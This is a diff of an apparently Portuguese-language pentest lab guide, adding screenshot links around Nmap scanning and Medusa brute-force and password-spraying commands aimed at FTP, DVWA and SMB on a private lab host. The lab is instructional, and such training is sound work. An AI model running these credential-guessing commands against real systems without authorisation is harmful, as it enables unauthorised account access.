@@ -24,11 +24,15 @@ O laboratório é configurado em um ambiente virtualizado (ex: Oracle VirtualBox
   - HTTP / DVWA (Porta 80)
   - SMB / Samba (Porta 445)
 
+![Topologia da Rede Host-Only](images/topologia.png)
+
 ### Validação Inicial da Conectividade
 ```bash
 ping -c 4 192.168.56.102
 nmap -sV -p 21,80,445 192.168.56.102
 ```
+
+![Varredura Nmap](images/nmap-scan.png)
 
 ---
 
@@ -59,6 +63,8 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ft
 ftp 192.168.56.102
 ```
 
+![Ataque Medusa FTP](images/medusa-ftp.png)
+
 ### Cenário 2: Automação em Formulário Web - DVWA
 Para testar formulários de autenticação web na aplicação vulnerável DVWA (configurada em nível *Low* ou *Medium*):
 1. Obtenha o cookie de sessão (`PHPSESSID`) autenticando-se previamente ou capture a requisição.
@@ -66,6 +72,8 @@ Para testar formulários de autenticação web na aplicação vulnerável DVWA (
 ```bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:"dvwa/vulnerabilities/brute/?username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect." -m FORM-METHOD:GET -m COOKIE:"PHPSESSID=<SEU_PHPSESSID>; security=low"
 ```
+
+![Ataque Medusa DVWA](images/medusa-dvwa.png)
 *(Nota: Ajustes adicionais nos parâmetros do formulário e cabeçalhos podem ser necessários conforme a versão específica).* 
 
 ### Cenário 3: Password Spraying em SMB
@@ -77,6 +85,8 @@ nmap -p 445 --script smb-enum-users 192.168.56.102
 ```bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M smbnt -t 4
 ```
+
+![Enumeração SMB e Ataque Medusa smbnt](images/medusa-smb.png)
 
 ---
 
